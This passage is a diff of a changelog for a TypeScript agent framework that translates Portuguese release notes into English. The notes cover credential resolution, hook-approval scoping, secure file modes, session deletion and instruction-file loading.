-  medição por trás (quantos dos símbolos dele já alcançam a raiz desta camada), e
-  `tests/integration/boundary-doorless-subpaths.test.ts` falha quando o SDK adiciona um subpath que
-  ninguém decidiu — o próximo buraco chega como teste vermelho com nome, não escondido atrás de uma
-  frase. Nada foi repassado em bloco: 25 subpaths novos sem consumidor pedindo é crescimento de
-  superfície que G7 e G11 proíbem (crossval-4-6-absorption T4.2).
-- **O índice de capacidades passa a cobrir os três pacotes que o cliente precisa, não um.**
-  Quatro das lacunas registradas pelo consumidor apontam para `loopzero-tui` e o índice só respondia
-  por `loopzero-agents`. Entraram seções para `loopzero-tui` e `loopzero-sdk`. O guarda foi
-  generalizado junto — senão a garantia da página ("todo símbolo aqui resolve") viraria "todo símbolo
-  de `loopzero-agents` aqui resolve", em silêncio. Ele lê agora a coluna *Import from* e resolve cada
-  linha no pacote que ela nomeia; um pacote sem `dist` construído **pula alto**, nunca passa
+- **The closed-boundary claim was false for 25 subpaths, and now says what was measured.**
+  `packages/agents/src/index.ts` declared that "the consumer imports ZERO `loopzero-sdk*` directly".
+  Measured against the consumed SDK (4.52.1): 25 published subpaths have no door at all in this layer,
+  and another 5 have partial coverage. A boundary documented as closed and measurably open is
+  worse than one documented as partial: the consumer reads the claim and stops looking, which is
+  exactly how someone ends up rebuilding what already exists. `check-surface-parity.mjs` could not
+  see this, and not through carelessness: it compares subpaths both packages publish under the
+  **same name**, and a subpath with no door here has no name to compare.
+  `scripts/lib/boundary-decisions.mjs` records a written decision per doorless subpath, with the
+  measurement behind it (how many of its symbols already reach this layer's root), and
+  `tests/integration/boundary-doorless-subpaths.test.ts` fails when the SDK adds a subpath that
+  nobody decided on: the next hole arrives as a named red test, not hidden behind a
+  sentence. Nothing was passed through wholesale: 25 new subpaths with no consumer asking is surface
+  growth that G7 and G11 forbid (crossval-4-6-absorption T4.2).
+- **The capability index now covers the three packages the client needs, not one.**
+  Four of the gaps the consumer recorded point to `loopzero-tui` and the index only answered
+  for `loopzero-agents`. Sections for `loopzero-tui` and `loopzero-sdk` were added. The guard was
+  generalized along with it; otherwise the page's guarantee ("every symbol here resolves") would silently become "every
+  `loopzero-agents` symbol here resolves". It now reads the *Import from* column and resolves each
+  row in the package it names; a package without a built `dist` **skips loudly**, never passes
   (crossval-4-6-absorption T4.2).
 
-- **As lacunas do consumidor passam a ser fechadas por mecanismo, não por coincidência**
-  (closes: U-1, closes: U-4, closes: U-6, closes: U-10). O registro do consumidor
-  (`LoopCode/BACKLOG.md § Upstream`) lista 8 linhas como abertas; verificado em 2026-08-16, **nenhuma
-  está totalmente aberta**. Cinco chegaram até ele por acidente — a mesma pessoa mantém os dois lados.
-  Um cliente sem essa sobreposição continua lendo "aberto" sobre capacidades que já existem e
-  continua reconstruindo. `check:changelog-closes` lê `.claude/rules/consumer-gaps.txt` e avisa quando
-  uma mudança toca um arquivo que responde a uma linha registrada sem nomeá-la aqui.
+- **The consumer's gaps are now closed by mechanism, not by coincidence**
+  (closes: U-1, closes: U-4, closes: U-6, closes: U-10). The consumer's register
+  (`LoopCode/BACKLOG.md § Upstream`) lists 8 rows as open; checked on 2026-08-16, **none
+  is fully open**. Five reached it by accident: the same person maintains both sides.
+  A client without that overlap keeps reading "open" about capabilities that already exist and
+  keeps rebuilding them. `check:changelog-closes` reads `.claude/rules/consumer-gaps.txt` and warns when
+  a change touches a file that answers a registered row without naming it here.
 
-  Estado medido, com o que está parcial dito como parcial:
+  Measured state, with what is partial stated as partial:
 
-  - **U-4 — já fechada, e o registro não sabe.** `assertSecureModes` é exportado de
-    `loopzero-agents/auth` (`auth-entry.ts:31`). A linha diz "privado". É o caso exemplar do porquê
-    desta task existir.
-  - **U-1 — parcial.** A metade de registry da deleção passou a ser alcançável (T2.2) e o oráculo de
-    liveness — a primitiva que responde *quais* projetos podem ser coletados — foi entregue (T3.2).
-    Uma primitiva de política de retenção continua sem existir; a linha não deve ser fechada inteira.
-  - **U-10 — parcial.** A metade do TUI fechou: `WindowView` reporta contagens desde a 0.53.0 e a
-    âncora que sobrava saiu em T3.4. O `readJsonlTail` continua sem devolver índice absoluto — T2.5
-    corrigiu outro defeito no mesmo arquivo (marcador casando por substring), não este.
-  - **U-6 — adjacente, não fechada.** T2.1 publicou `WRITE_SCOPED_TOOLS` e `shouldAutoApprove`, que
-    respondem *quais ferramentas escrevem*. A pergunta da linha é sobre o **modo de sandbox**, e essa
-    continua sem export.
-  - U-2, U-3, U-5, U-7, U-8, U-9 e U-11 foram verificados fechados e alcançáveis durante a
-    cross-validation; ficam registrados aqui porque o registro do consumidor ainda os mostra abertos.
+  - **U-4: already closed, and the register does not know it.** `assertSecureModes` is exported from
+    `loopzero-agents/auth` (`auth-entry.ts:31`). The row says "private". It is the textbook case of why
+    this task exists.
+  - **U-1: partial.** The registry half of deletion became reachable (T2.2) and the liveness
+    oracle (the primitive that answers *which* projects can be collected) was delivered (T3.2).
+    A retention policy primitive still does not exist; the row should not be closed entirely.
+  - **U-10: partial.** The TUI half closed: `WindowView` reports counts since 0.53.0 and the
+    leftover anchor went away in T3.4. `readJsonlTail` still does not return an absolute index; T2.5
+    fixed a different defect in the same file (a marker matching by substring), not this one.
+  - **U-6: adjacent, not closed.** T2.1 published `WRITE_SCOPED_TOOLS` and `shouldAutoApprove`, which
+    answer *which tools write*. The row's question is about the **sandbox mode**, and that one
+    is still not exported.
+  - U-2, U-3, U-5, U-7, U-8, U-9 and U-11 were verified closed and reachable during the
+    cross-validation; they are recorded here because the consumer's register still shows them as open.
 
-- **`transcriptRootHint` explica uma lista de sessoes vazia.** O consumidor escrevia esse aviso, e
-  a evidencia de dono estava no proprio codigo: ele lia `LOOPZERO_HOME` — variavel deste pacote — e
-  listava o layout `projects/`, cujo dono virou `projectsRoot()` em `b30fe9f1`. Um produto nao
-  deveria explicar um diretorio que nao controla e nao mudou. E dica, nunca reparo: mover
-  transcripts e decisao de operador (T2.6).
-- **`createPendingLedger` ganhou o slot que o mantinha sem adocao.** O ledger publicado nao era
-  usado pela unica superficie real, e a razao medida era forma: ele lembra QUE uma decisao esta
-  pendente, e a superficie tambem precisa pendurar o proprio estado de render no mesmo item. Sem o
-  slot, adotar significava manter um SEGUNDO mapa com a mesma chave — pior que o mapa unico que ela
-  ja tinha. Um parametro de tipo com default, entao nenhum call site existente muda (T2.7).
+- **`transcriptRootHint` explains an empty session list.** The consumer wrote that warning, and
+  the evidence of ownership was in its own code: it read `LOOPZERO_HOME` (a variable of this package) and
+  listed the `projects/` layout, whose owner became `projectsRoot()` in `b30fe9f1`. A product should not
+  have to explain a directory it does not control and did not change. It is a hint, never a repair: moving
+  transcripts is an operator decision (T2.6).
+- **`createPendingLedger` gained the slot that kept it from being adopted.** The published ledger was not
+  used by the only real surface, and the measured reason was shape: it remembers THAT a decision is
+  pending, and the surface also needs to hang its own render state on the same item. Without the
+  slot, adopting meant keeping a SECOND map with the same key, worse than the single map it
+  already had. A type parameter with a default, so no existing call site changes (T2.7).
 
-- **A metade de registro da delecao de sessao ficou alcancavel.** `deleteSession` e
-  `runTranscriptGC` passam a aceitar um `removeFromRegistry` ASSINCRONO. O `Agent.delete` do SDK
-  devolve `Promise<void>` e e o unico registro de agentes do ecossistema, entao o seam sincrono nao
-  podia ser satisfeito honestamente por ninguem — o proprio arquivo dizia isso. A recusa anterior
-  estava certa sobre o bug (truthiness reportava remocao antes dela acontecer) e errada sobre a
-  causa: o conserto e AGUARDAR. O `runTranscriptGC` nao tinha seam nenhum e deixava o registro
-  apontando para transcripts deletados, estado que nenhuma varredura futura repara. Ordem invariante:
-  registro primeiro, unlink depois — falha no registro deixa o arquivo em disco, porque um arquivo
-  orfao a proxima varredura coleta e uma entrada orfa ninguem coleta (T2.2, BREAKING: as duas
-  funcoes agora sao async).
+- **The registry half of session deletion became reachable.** `deleteSession` and
+  `runTranscriptGC` now accept an ASYNCHRONOUS `removeFromRegistry`. The SDK's `Agent.delete`
+  returns `Promise<void>` and is the only agent registry in the ecosystem, so the synchronous seam could
+  not be honestly satisfied by anyone; the file itself said so. The previous refusal
+  was right about the bug (truthiness reported removal before it happened) and wrong about the
+  cause: the fix is to AWAIT. `runTranscriptGC` had no seam at all and left the registry
+  pointing to deleted transcripts, a state no future sweep repairs. Invariant order:
+  registry first, unlink after; a registry failure leaves the file on disk, because an orphan
+  file is collected by the next sweep and an orphan entry is collected by nobody (T2.2, BREAKING: both
+  functions are now async).
 
-- **A regra de auto-aprovacao virou um simbolo que uma superficie pode chamar.**
-  `shouldAutoApprove(mode, toolName, posture?)` e `ApprovalMode` saem em `loopzero-agents/bridge`.
-  O `applyPosture` ja tinha a regra, mas so o TIPO atravessava e a assinatura respondia outra
-  pergunta — no momento da fabrica, enquanto uma TUI pergunta por evento. Por isso o consumidor
-  escreveu a regra duas vezes, o que o proprio `approval-posture.ts:69-72` chama de violacao G12.
-  As duas cicatrizes dele viraram um invariante: posture ausente NUNCA auto-aprova (B-006), e
-  posture nao-enforced tambem nao (B-021). O `applyPosture` passa a avaliar a condicao pelo mesmo
-  predicado, entao a regra vive uma vez de fato (T2.1).
+- **The auto-approval rule became a symbol a surface can call.**
+  `shouldAutoApprove(mode, toolName, posture?)` and `ApprovalMode` ship in `loopzero-agents/bridge`.
+  `applyPosture` already had the rule, but only the TYPE crossed and the signature answered a different
+  question (at factory time, while a TUI asks per event). That is why the consumer
+  wrote the rule twice, which its own `approval-posture.ts:69-72` calls a G12 violation.
+  Its two scars became an invariant: a missing posture NEVER auto-approves (B-006), and
+  a non-enforced posture does not either (B-021). `applyPosture` now evaluates the condition through the same
+  predicate, so the rule really lives once (T2.1).
 
-- **A classe-base de erro ganhou teste de regressão.** `LoopZeroAgentError` e `isTransientError` já
-  eram alcançáveis a partir de `loopzero-agents` pelo forward `export *`, ao contrário do que duas
-  medições independentes afirmaram — ambas fizeram grep no `.d.ts` e viram só o `import`. Nenhum
-  re-export foi adicionado; o que faltava era o teste que teria contradito a afirmação, e que agora
-  falha se um refactor futuro trocar os forwards por listas explícitas (T1.1).
+- **The base error class got a regression test.** `LoopZeroAgentError` and `isTransientError` were already
+  reachable from `loopzero-agents` through the `export *` forward, contrary to what two
+  independent measurements claimed: both grepped the `.d.ts` and saw only the `import`. No
+  re-export was added; what was missing was the test that would have contradicted the claim, and that now
+  fails if a future refactor swaps the forwards for explicit lists (T1.1).
 
 ## [loopzero-agents 9.4.0] - 2026-08-15
 
 ### Added
 
-- **`loadInstructionTree` aceita a ordem da varredura.** O predicado tornou uma pasta de regras
-  percorrível e deixou a ordem que uma *árvore* de instruções precisa — arquivos antes de descer,
-  porque lá o externo enuncia e o interno refina. Uma *pasta* de regras é a forma oposta: os arquivos
-  são pares, e o contrato é que o mesmo diretório monte o mesmo prompt em qualquer máquina, numa
-  passagem alfabética. Meia capacidade é um defeito próprio. `'outward-in'` continua o padrão.
-- **Comandos em subpastas deixam de ser invisíveis.** O carregador parava em `!isFile()`, então um
-  comando namespaceado não era "sem suporte" — era invisível: sem aviso, sem erro, o arquivo lá e o
-  comando inexistente. O nome passa a ser o caminho relativo sem a extensão (`frontend/component`);
-  como renderizar continua sendo do produto, porque os dois produtos conhecidos já discordam.
-- **`CustomCommand.frontmatter` — o produto lê as próprias chaves.** O carregador conhece uma
-  (`description`); os comandos de um produto declaram mais, e os conjuntos não coincidem. Custo
-  medido de não carregar as linhas: o consumidor mais próximo escreveu um carregador de 122 linhas —
-  mesmos diretórios, mesmo gate de confiança, mesma precedência — porque o resultado não lhe dava de
-  onde ler `model`, `agent` ou `subtask`.
-- **Um `paths:` declarado e ilegível deixa de virar "sem escopo".** `InstructionBlock` ganha
-  `scopesUnreadable`. A leitura de frontmatter nunca falha — ela extrai o que consegue — então um
-  `paths:` cujo valor não pôde ser lido devolvia `[]`, o mesmo valor de um arquivo que não declarou
-  escopo nenhum. Quem renderizasse isso transformava uma regra escrita para um subdiretório numa
-  regra que vale em todo lugar, sem nada dizer. Alargar escopo em silêncio é a única falha de
-  frontmatter com consequência: o modelo obedece a regra fora dos arquivos para os quais ela foi
-  escrita.
-- **`projectsRoot(root?)` — um dono só para onde ficam os transcripts de cada projeto.**
-  `join(root, 'projects', …)` estava escrito em três lugares, um deles fora do framework. O modo de
-  falha é silencioso: quem enumera protege a leitura com `existsSync(root) ? readdir(root) : []`,
-  então um segmento que deixa de casar não lança — devolve lista vazia. A varredura acha nada, apaga
-  nada e reporta sucesso.
-- **Uma pasta de regras agora pode ser percorrida pelo framework.** `loadInstructionTree` aceita um
-  predicado em `fileNames`, além da lista de nomes exatos. Uma lista só alcança arquivos que quem
-  chama consegue nomear de antemão; numa pasta de regras quem escolhe os nomes é o usuário. Sem
-  isso, o consumidor mais próximo escreveu a própria varredura de 112 linhas — orçamento, teto de
-  profundidade e guarda de ciclo — só para perguntar `entry.endsWith('.md')`.
+- **`loadInstructionTree` accepts the walk order.** The predicate made a rules folder
+  walkable and kept the order an instruction *tree* needs (files before descending,
+  because there the outer one states and the inner one refines). A rules *folder* is the opposite shape: the files
+  are peers, and the contract is that the same directory assembles the same prompt on any machine, in an
+  alphabetical pass. Half a capability is a defect of its own. `'outward-in'` stays the default.
+- **Commands in subfolders are no longer invisible.** The loader stopped at `!isFile()`, so a
+  namespaced command was not "unsupported": it was invisible, with no warning, no error, the file there and the
+  command nonexistent. The name becomes the relative path without the extension (`frontend/component`);
+  how to render it is still up to the product, because the two known products already disagree.
+- **`CustomCommand.frontmatter`: the product reads its own keys.** The loader knows one
+  (`description`); a product's commands declare more, and the sets do not coincide. The measured
+  cost of not carrying the lines: the nearest consumer wrote a 122-line loader
+  (same directories, same trust gate, same precedence) because the result gave it nowhere
+  to read `model`, `agent` or `subtask` from.
+- **A declared but unreadable `paths:` no longer becomes "no scope".** `InstructionBlock` gains
+  `scopesUnreadable`. Frontmatter reading never fails (it extracts what it can) so a
+  `paths:` whose value could not be read returned `[]`, the same value as a file that declared no
+  scope at all. Whoever rendered that turned a rule written for a subdirectory into a
+  rule that applies everywhere, without saying anything. Silently widening scope is the only frontmatter
+  failure with consequences: the model obeys the rule outside the files it was
+  written for.
+- **`projectsRoot(root?)`: a single owner for where each project's transcripts live.**
+  `join(root, 'projects', …)` was written in three places, one of them outside the framework. The failure
+  mode is silent: whoever enumerates guards the read with `existsSync(root) ? readdir(root) : []`,
+  so a segment that stops matching does not throw, it returns an empty list. The sweep finds nothing, deletes
+  nothing and reports success.
+- **A rules folder can now be walked by the framework.** `loadInstructionTree` accepts a
+  predicate in `fileNames`, in addition to the list of exact names. A list only reaches files the caller
+  can name in advance; in a rules folder the user chooses the names. Without
+  this, the nearest consumer wrote its own 112-line walk (budget, depth ceiling
+  and cycle guard) just to ask `entry.endsWith('.md')`.
 
 ### Fixed
 
-- **Uma lista `paths:` sem fechamento deixa de virar escopo.** `paths: [unclosed` devolvia o escopo
-  `unclose`, porque `lastIndexOf(']')` é -1 e o `slice` cortava o último caractere. Pior que lista
-  vazia: um escopo que existe suprime o sinal de ilegível, então a regra parecia corretamente
-  escopada — para um caminho que não casa nada — e deixava de valer em silêncio.
-- **O teto de profundidade passa a dizer onde parou.** O de arquivos já se anunciava; este era um
-  `return false` mudo, indistinguível de um diretório sem mais nada — o que manda quem escreveu o
-  arquivo procurar um erro de digitação num nome que está certo.
-- **Frontmatter volta a ser lido em arquivos CRLF.** A separação era por `'\n'`, então num checkout
-  Windows a linha de fechamento é `'---\r'` e nunca casava a cerca: um arquivo válido virava
-  "frontmatter nunca fecha" e era pulado — em silêncio, com o aviso culpando um `---` que está lá.
-  A armadilha ia um nível abaixo: `.` não casa `\r` e `$` não casa antes dele, então o item de lista
-  do `paths:` falhava e o escopo vinha vazio. Corrigir só a cerca teria trocado "o arquivo é pulado"
-  por "o arquivo é lido e fica sem escopo" — pior, porque regra que vale em todo lugar parece
-  funcionar.
-- **Apagar uma sessão deixou de relatar uma remoção que não aconteceu.** `deleteSession` aceitava um
-  `removeFromRegistry` e reportava `registryRemoved: true` quando ele era assíncrono — uma Promise é
-  truthy, então o campo afirmava antes de a remoção ocorrer, e uma rejeição virava unhandled. Como o
-  único registro de agentes do ecossistema (`Agent.delete`) é assíncrono, todo chamador real caía
-  nisso. Agora a checagem roda **antes** de o transcript ser apagado, então a recusa deixa a sessão
-  intacta para o chamador tentar de novo.
+- **An unclosed `paths:` list no longer becomes a scope.** `paths: [unclosed` returned the scope
+  `unclose`, because `lastIndexOf(']')` is -1 and the `slice` cut the last character. Worse than an empty
+  list: a scope that exists suppresses the unreadable signal, so the rule looked correctly
+  scoped (to a path that matches nothing) and silently stopped applying.
+- **The depth ceiling now says where it stopped.** The file one already announced itself; this one was a
+  silent `return false`, indistinguishable from a directory with nothing more in it, which sends whoever wrote the
+  file looking for a typo in a name that is correct.
+- **Frontmatter is read again in CRLF files.** Splitting was on `'\n'`, so on a Windows
+  checkout the closing line is `'---\r'` and never matched the fence: a valid file became
+  "frontmatter never closes" and was skipped, silently, with the warning blaming a `---` that is there.
+  The trap went one level deeper: `.` does not match `\r` and `$` does not match before it, so the
+  `paths:` list item failed and the scope came back empty. Fixing only the fence would have swapped "the file is skipped"
+  for "the file is read and has no scope", which is worse, because a rule that applies everywhere looks like it
+  works.
+- **Deleting a session no longer reports a removal that did not happen.** `deleteSession` accepted a
+  `removeFromRegistry` and reported `registryRemoved: true` when it was asynchronous: a Promise is
+  truthy, so the field asserted before the removal happened, and a rejection became unhandled. Since the
+  only agent registry in the ecosystem (`Agent.delete`) is asynchronous, every real caller fell
+  into this. The check now runs **before** the transcript is deleted, so the refusal leaves the session
+  intact for the caller to try again.
 
 ### Changed
 
-- **`loopzero` passa a exigir `loopzero-sdk@^4.52.1` como peer** (era `^4.49.0`). O piso antigo ja era
-  inalcancavel: `loopzero-agents` depende de `^4.52.1` e `loopzero` depende de `agents`, entao nenhuma
-  arvore real instalava 4.49.x. O manifesto anunciava uma combinacao que ninguem testava.
+- **`loopzero` now requires `loopzero-sdk@^4.52.1` as a peer** (it was `^4.49.0`). The old floor was already
+  unreachable: `loopzero-agents` depends on `^4.52.1` and `loopzero` depends on `agents`, so no
+  real tree installed 4.49.x. The manifest advertised a combination nobody tested.
 
 ### Added
 
-- **O agente agora pode pedir ao framework que delegue.** `createDelegateTool` em
-  `loopzero-agents/tools` entrega a delegação a um sub-agente local como uma ferramenta que o
-  próprio modelo chama no meio do turno — antes existiam 23 ferramentas para tudo, e delegação era a
-  única capacidade que só a aplicação alcançava. Recusa roster vazio, nomes duplicados e credencial
-  ausente na construção, não na primeira chamada; falhas de orçamento e timeout voltam como JSON que
-  o modelo consegue interpretar, em vez de encerrar o turno do pai (#22).
+- **The agent can now ask the framework to delegate.** `createDelegateTool` in
+  `loopzero-agents/tools` ships delegation to a local sub-agent as a tool the
+  model itself calls mid-turn. Before, there were 23 tools for everything, and delegation was the
+  only capability only the application could reach. It refuses an empty roster, duplicate names and a missing
+  credential at construction, not on the first call; budget and timeout failures come back as JSON
+  the model can interpret, instead of ending the parent's turn (#22).
 
 ### Changed
 
-- **A tabela de prefixos passa a ter UM dono.** A coerencia chave↔provider restatava os prefixos;
-  agora ela PERGUNTA ao SDK (`providerFromApiKeyPrefix`, ordenacao derivada do comprimento). A
-  duplicacao so existia porque o simbolo estava exportado em runtime e ausente do `.d.ts` ate o
-  `loopzero-sdk@4.52.1`. `keyPrefix` no descritor vira escape hatch para um provider que o SDK nunca
-  ouviu falar, e so um desacordo POSITIVO e recusado. Quem surfaced o momento de fazer isso foi o
-  gate de paridade — `./auth` e o unico subpath sob gate duro, e ninguem precisou lembrar.
+- **The prefix table now has ONE owner.** The key↔provider coherence check restated the prefixes;
+  now it ASKS the SDK (`providerFromApiKeyPrefix`, ordering derived from length). The
+  duplication only existed because the symbol was exported at runtime and missing from `.d.ts` until
+  `loopzero-sdk@4.52.1`. `keyPrefix` on the descriptor becomes an escape hatch for a provider the SDK never
+  heard of, and only a POSITIVE disagreement is refused. What surfaced the moment to do this was the
+  parity gate: `./auth` is the only subpath under a hard gate, and nobody had to remember.
 
 ### Fixed
 
-- **O resolver passa a LER a credencial de chave de API que `writeCredential` escreve.** Ele lia de
-  volta apenas a variante `oauth` — usava `readStoredOAuth`, que por construcao so responde uma
-  delas. O framework conseguia GRAVAR uma chave que nada nele conseguia depois usar, que e por que o
-  consumidor medido mantinha o proprio leitor de arquivo. Escrever sem conseguir ler e a mesma classe
-  de uma capacidade que existe e nao se alcanca.
+- **The resolver now READS the API key credential that `writeCredential` writes.** It read
+  back only the `oauth` variant: it used `readStoredOAuth`, which by construction only answers one
+  of them. The framework could WRITE a key that nothing in it could later use, which is why the
+  measured consumer kept its own file reader. Writing without being able to read is the same class
+  as a capability that exists and cannot be reached.
 
 ### Added
 
-- **`resolveAgentCredential` — a montagem de autenticacao, para um app novo nao reescrever nenhuma.**
-  O framework ja entregava as PECAS (store em 0600, device flow RFC 8628, refresh, `writeCredential`)
-  e nao entregava a MONTAGEM. Medido no consumidor mais proximo: ele importa seis simbolos nossos e
-  escreve ~250 linhas em cima, nenhuma sobre o dominio dele — sao a politica de resolucao que todo
-  app de agente de terminal precisa e nenhum conseguia importar.
+- **`resolveAgentCredential`: the authentication assembly, so a new app does not rewrite any of it.**
+  The framework already shipped the PIECES (store at 0600, RFC 8628 device flow, refresh, `writeCredential`)
+  and did not ship the ASSEMBLY. Measured on the nearest consumer: it imports six of our symbols and
+  writes ~250 lines on top, none about its own domain: they are the resolution policy every
+  terminal agent app needs and none could import.
 
-  O criterio nao foi "a politica existe como funcao", e sim **um app novo obtem auth funcionando sem
-  escrever a montagem**:
+  The criterion was not "the policy exists as a function", but **a new app gets working auth without
+  writing the assembly**:
 
-  - **`DEFAULT_PROVIDERS`** — openrouter, anthropic, openai com variavel, prioridade e prefixo. O
-    consumidor abre com TRES tabelas a mao dizendo isto. Prioridades espacadas de 10 para caber um
-    provider entre dois padroes sem renumerar.
-  - **`resolveAgentCredential({ env })`** — a chamada unica, com tudo sobrescrivivel: `providers`
-    para estreitar (produto que so fala com um) ou estender (gateway self-hosted).
-  - **Pin que se recusa a cair** (`LOOPZERO_PROVIDER`). Cair mandaria a requisicao — e a conta, e os
-    dados — para um provider que o operador nao escolheu. Typo no nome tambem e recusado: um erro de
-    digitacao nao pode desligar o pin em silencio.
-  - **Coerencia chave↔provider** via `keyPrefix`. `ANTHROPIC_API_KEY=sk-proj-…` e colagem na
-    variavel errada, pega de graca em vez de virar 401 remoto que nao fala do desencontro.
-  - **`requireCredential`** + `CredentialNotFoundError` carregando ONDE procurou.
+  - **`DEFAULT_PROVIDERS`**: openrouter, anthropic, openai with variable, priority and prefix. The
+    consumer opens with THREE hand-written tables saying this. Priorities spaced by 10 so a
+    provider fits between two defaults without renumbering.
+  - **`resolveAgentCredential({ env })`**: the single call, with everything overridable: `providers`
+    to narrow (a product that only talks to one) or extend (a self-hosted gateway).
+  - **A pin that refuses to fall through** (`LOOPZERO_PROVIDER`). Falling through would send the request (and the bill, and the
+    data) to a provider the operator did not choose. A typo in the name is also refused: a typing
+    mistake cannot silently turn the pin off.
+  - **Key↔provider coherence** via `keyPrefix`. `ANTHROPIC_API_KEY=sk-proj-…` is a paste into the
+    wrong variable, caught for free instead of becoming a remote 401 that does not mention the mismatch.
+  - **`requireCredential`** + `CredentialNotFoundError` carrying WHERE it looked.
 
-  `resolveCredential` segue devolvendo `undefined` — a forma nao-lancante e o que a primeira execucao
-  quer. Duas funcoes em vez de uma flag, para a intencao ficar visivel no call site.
+  `resolveCredential` keeps returning `undefined`: the non-throwing form is what the first run
+  wants. Two functions instead of a flag, so the intent is visible at the call site.
 
-  Os prefixos vivem aqui E no SDK, o que nao e ideal e esta GUARDADO: um teste falha quando as duas
-  tabelas discordam. O simbolo do SDK esta exportado em runtime e ausente do `auth/index.d.ts`
-  (medido contra 4.52.0), entao um import tipado nao resolve — guardado por CI em vez de esperado,
-  porque foi uma tabela a mao sem guarda que produziu o bug de longest-prefix.
+  The prefixes live here AND in the SDK, which is not ideal and is GUARDED: a test fails when the two
+  tables disagree. The SDK symbol is exported at runtime and missing from `auth/index.d.ts`
+  (measured against 4.52.0), so a typed import does not resolve; guarded by CI instead of hoped for,
+  because it was an unguarded hand-written table that produced the longest-prefix bug.
 
 ### Added
 
-- **`HookApprovalStore` ganha escopo por PROJETO (9.0.0, BREAKING) e `approvals(scope)` (9.1.0).** O
-  store chaveava so pelo fingerprint, o que torna uma aprovacao valida na maquina inteira: um hook
-  aprovado num repositorio ficava pre-aprovado ao abrir outro recem-clonado. O consumidor medido
-  chaveia por diretorio exatamente por isso — e nao conseguia adotar o nosso sem ALARGAR a propria
-  postura de seguranca, a unica direcao que uma absorcao nunca pode tomar. `scope` e obrigatorio,
-  pela mesma razao que `approved` e obrigatorio em `buildHookHandlers`.
+- **`HookApprovalStore` gains per-PROJECT scope (9.0.0, BREAKING) and `approvals(scope)` (9.1.0).** The
+  store was keyed only by fingerprint, which makes an approval valid on the whole machine: a hook
+  approved in one repository stayed pre-approved when opening another freshly cloned one. The measured consumer
+  keys by directory for exactly this reason, and could not adopt ours without WIDENING its own
+  security posture, the one direction an absorption can never take. `scope` is required,
+  for the same reason `approved` is required in `buildHookHandlers`.
 
-  `approvals(scope)` devolve os registros, nao so os hashes: uma tela de consentimento precisa dizer
-  QUAL comando foi aprovado e quando.
+  `approvals(scope)` returns the records, not just the hashes: a consent screen needs to say
+  WHICH command was approved and when.
 
 ### Fixed
 
-- **`readSecureJson` recusa um store que outro usuario local pode ESCREVER (9.1.1).**
-  `ensureSecureDir` segurava o DIRETORIO em owner-only e a leitura entao abria o ARQUIVO sem olhar o
-  modo dele. Um `hook-approvals.json` deixado group- ou world-writable — por uma versao antiga, por
-  um umask ruim, por quem tivesse acesso de escrita — era lido como autoritativo. Esse arquivo decide
-  quais linhas de comando chegam ao `spawn(cmd, { shell: true })`.
+- **`readSecureJson` refuses a store another local user can WRITE (9.1.1).**
+  `ensureSecureDir` kept the DIRECTORY owner-only and the read then opened the FILE without checking its
+  mode. A `hook-approvals.json` left group- or world-writable (by an old version, by
+  a bad umask, by anyone with write access) was read as authoritative. That file decides
+  which command lines reach `spawn(cmd, { shell: true })`.
 
-  Falha FECHADA e reporta via `lastReadError`, em vez de lancar: um store ilegivel ja significa "nada
-  aprovado", e o turno do chamador nao deve terminar por causa disso. Silencio tornaria um store
-  adulterado indistinguivel de um vazio. Recusado em vez de reparado — apertar o modo em silencio
-  esconderia que algo o mudou, que e o fato que importa saber.
+  It fails CLOSED and reports via `lastReadError`, instead of throwing: an unreadable store already means "nothing
+  approved", and the caller's turn should not end because of it. Silence would make a tampered
+  store indistinguishable from an empty one. Refused instead of repaired: tightening the mode silently
+  would hide that something changed it, which is the fact that matters.
 
-- **`TrustStore` garante o modo do DIRETORIO (9.0.1).** Chamava `mkdirSync` sem modo e sem reparo, e
-  o argumento `mode` e no-op num diretorio existente — este e compartilhado com a raiz de
-  transcricoes do SDK, entao quem cria primeiro decide. Medido: 0775 por umask, ou 0777. Os dois
-  stores irmaos ja passavam por `ensureSecureDir`; tres stores gateando execucao e so dois impunham
-  a propriedade.
+- **`TrustStore` guarantees the DIRECTORY's mode (9.0.1).** It called `mkdirSync` without a mode and without repair, and
+  the `mode` argument is a no-op on an existing directory; this one is shared with the SDK's
+  transcripts root, so whoever creates it first decides. Measured: 0775 from umask, or 0777. The two
+  sibling stores already went through `ensureSecureDir`; three stores gating execution and only two enforced
+  the property.
 
-  As tres lacunas foram achadas ao TENTAR a migracao do consumidor, nao ao revisar o desenho.
-
-### Added
-
-- **`expandInstructionImports` fica alcancavel por si so, e ganha dois seams.** A expansao de
-  `@file.md` entrou colada ao `loadInstructionTree` e alcancavel so atraves dele — o mesmo defeito
-  que este ciclo inteiro persegue, cometido enquanto o consertava. A CAMINHADA e a EXPANSAO sao
-  capacidades separadas, e so uma delas e universal: um produto cuja convencao e a cadeia de
-  ancestrais (subir do diretorio de trabalho ate a raiz git) precisa da propria caminhada e da mesma
-  expansao. Achado ao tentar a migracao de verdade, nao ao revisar o desenho.
-
-  Os dois seams vieram da mesma tentativa, e nenhum e um botao inventado para um chamador
-  hipotetico:
-
-  - **`wrap`** — o consumidor cerca o conteudo importado com marcadores `--- import: x ---`, que
-    aparecem no prompt do modelo. Sem o seam, a troca mudaria em silencio o que o produto envia.
-    Apresentacao e de quem chama.
-  - **`alreadyLoaded`** — uma caminhada que coleta os arquivos primeiro e expande depois ja leu parte
-    do que um import pode nomear. Sem o seam, esse arquivo entra no prompt duas vezes.
-
-  Ambos opcionais: sem eles, o comportamento e byte-a-byte o de antes.
+  All three gaps were found while TRYING the consumer migration, not while reviewing the design.
 
 ### Added
 
-- **`credentialSources` — onde o resolver procurou, para a mensagem que ele nao escreve.**
-  `resolveCredential` devolve `undefined` quando nada esta configurado, e isso fica: chave ausente e
-  o estado ordinario de primeira execucao, e lancar torna o proximo passo do chamador mais dificil,
-  nao mais facil. O que `undefined` nao consegue dizer e ONDE procurou — entao um produto que
-  renderiza "nenhuma credencial encontrada" ou imprime exatamente isso, a frase menos util
-  disponivel, ou reconstroi a precedencia do resolver para nomear os lugares. O consumidor medido
-  construiu a segunda, com uma lista `attempts` no proprio tipo de erro.
+- **`expandInstructionImports` becomes reachable on its own, and gains two seams.** The `@file.md`
+  expansion went in glued to `loadInstructionTree` and reachable only through it: the same defect
+  this whole cycle is chasing, committed while fixing it. The WALK and the EXPANSION are
+  separate capabilities, and only one of them is universal: a product whose convention is the ancestor
+  chain (going up from the working directory to the git root) needs its own walk and the same
+  expansion. Found while really trying the migration, not while reviewing the design.
 
-  Reportar e deliberadamente uma SEGUNDA pergunta, nao um tipo de retorno mais rico: mudar a forma do
